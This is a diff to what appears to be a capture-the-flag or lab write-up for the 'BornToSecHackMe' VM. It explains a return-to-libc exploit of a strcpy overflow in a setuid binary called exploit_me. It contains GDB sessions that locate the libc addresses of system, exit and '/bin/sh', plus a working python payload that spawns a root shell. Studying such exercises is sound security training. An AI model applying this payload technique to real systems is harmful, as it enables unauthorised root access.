@@ -1512,18 +1512,13 @@ So if we provide an argument when executing `exploit_me` it will be copied into 
 
 The vulnerability here comes from the use of strcpy with a destination size of 140. We can cause a buffer overflow and then inject the call of a shell with user root.
 
+In order to do so, we can use a return-to-libc exploit. [[xxx]](https://www.ired.team/offensive-security/code-injection-process-injection/binary-exploitation/return-to-libc-ret2libc) With this we only need to find the address of `exploit_me`'s `exit()`-call and overwrite it with a `system()`-call that takes `"/bin/sh"` as an argument. First we need those memory addresses.
+
+We can find out more with GDB. 
+
 ```console
 zaz@BornToSecHackMe:~$ gdb exploit_me
-GNU gdb (Ubuntu/Linaro 7.4-2012.04-0ubuntu2.1) 7.4-2012.04
-Copyright (C) 2012 Free Software Foundation, Inc.
-License GPLv3+: GNU GPL version 3 or later <http://gnu.org/licenses/gpl.html>
-This is free software: you are free to change and redistribute it.
-There is NO WARRANTY, to the extent permitted by law.  Type "show copying"
-and "show warranty" for details.
-This GDB was configured as "i686-linux-gnu".
-For bug reporting instructions, please see:
-<http://bugs.launchpad.net/gdb-linaro/>...
-Reading symbols from /home/zaz/exploit_me...(no debugging symbols found)...done.
+[...]
 (gdb) disas main
 Dump of assembler code for function main:
    0x080483f4 <+0>:	push   %ebp
@@ -1558,21 +1553,28 @@ Breakpoint 1, 0xb7eb0200 in ?? () from /lib/i386-linux-gnu/libc.so.6
 $1 = {<text variable, no debug info>} 0xb7e6b060 <system>
 (gdb) print exit
 $2 = {<text variable, no debug info>} 0xb7e5ebe0 <exit>
-(gdb) find &system,+987654321,"/bin/bash"
+(gdb) find &system,+987654321,"/bin/sh"
 0xb7f8cc58
-(gdb) q
-A debugging session is active.
+```
 
-	Inferior 1 [process 2313] will be killed.
+After disassembling the `main()` we can set a breakpoint at `strcpy()` and `print` the addresses we need. To get our `"/bin/sh"` string, we can use a `find` within GDB on libc, which contains that string. 
 
-Quit anyway? (y or n) y
+This leaves us with the following addresses, which we need to convert:
+
+```
+system     0xb7e6b060 -> \x60\xb0\xe6\xb7
+exit       0xb7e5ebe0 -> \xe0\xeb\xe5\xb7
+"/bin/sh"  0xb7f8cc58 -> \x58\xcc\xf8\xb7
+```
+
+Now we can build a simple payload using python.
+
+```console
 zaz@BornToSecHackMe:~$ ./exploit_me `python -c 'print("A"*140 + "\x60\xb0\xe6\xb7" + "\xe0\xeb\xe5\xb7" + "\x58\xcc\xf8\xb7")'`
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA`�����X��
 # whoami
 root
 ```
-
-This is the guide: [link](https://www.ired.team/offensive-security/code-injection-process-injection/binary-exploitation/return-to-libc-ret2libc)
 
 # Appendix
 
